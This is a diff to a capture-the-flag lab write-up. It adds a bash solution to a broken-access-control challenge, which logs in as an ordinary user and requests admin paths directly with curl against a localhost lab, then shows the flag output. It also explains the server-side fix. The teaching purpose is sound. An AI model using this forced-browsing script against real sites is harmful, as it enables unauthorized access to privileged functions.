@@ -138,6 +138,49 @@ $ python3 solves/s25_bac.py
 
 **Why it works:** Authorization lived in the template (whether to render a link), not in the endpoint. Each privileged handler must verify `session.role == "admin"` itself (ideally via a decorator applied to every admin route).
 
+### Kali terminal solution
+
+The same lab challenge solved from a Kali Linux terminal with standard tools (verified: the script below is run by `run_all.py` and must print the flag, see `RESULTS.md`).
+
+<!-- BEGIN demo-kali s25 -->
+_File: `challenges/web/scripts/lab/solves/s25_bac.sh` (run from `solves/`)_
+
+```bash
+#!/usr/bin/env bash
+# 25 Broken access control from a Kali terminal: log in as a normal user, request admin paths directly with the same cookie jar.
+set -eu            # (no pipefail: `cmd | head` would abort on SIGPIPE)
+T=http://localhost:5000; J=/tmp/wk/w25.jar; rm -f $J
+curl -s -c $J -b $J -X POST -d user=player $T/bac/register >/dev/null
+for p in /bac/admin /bac/admin/users /bac/admin/report; do
+  printf '%-20s %s\n' "$p" "$(curl -s -b $J -o /tmp/wk/w25.$$ -w '%{http_code}' $T$p) $(head -c 90 /tmp/wk/w25.$$)"
+  cat /tmp/wk/w25.$$ >> /tmp/wk/w25.all
+done
+echo "[*] without a session: $(curl -s -o /dev/null -w '%{http_code}' $T/bac/admin/report)"
+echo "[+] FLAG: $(grep -ao 'FLAG{[^}]*}' /tmp/wk/w25.all | head -1)"; rm -f /tmp/wk/w25.all /tmp/wk/w25.$$
+```
+<!-- END demo-kali s25 -->
+
+Output of the verified run:
+
+<!-- BEGIN demo-kali-output s25 -->
+```text
+$ bash solves/s25_bac.sh
+/bac/admin           404 <!doctype html>
+<html lang=en>
+<title>404 Not Found</title>
+<h1>Not Found</h1>
+<p>The requ
+/bac/admin/users     404 <!doctype html>
+<html lang=en>
+<title>404 Not Found</title>
+<h1>Not Found</h1>
+<p>The requ
+/bac/admin/report    200 {"flag":"FLAG{hidden_button_is_not_authorization}","report":"quarterly numbers"}
+[*] without a session: 401
+[+] FLAG: FLAG{hidden_button_is_not_authorization}
+```
+<!-- END demo-kali-output s25 -->
+
 ## Troubleshooting and advanced approaches
 
 ### Common mistakes and dead ends
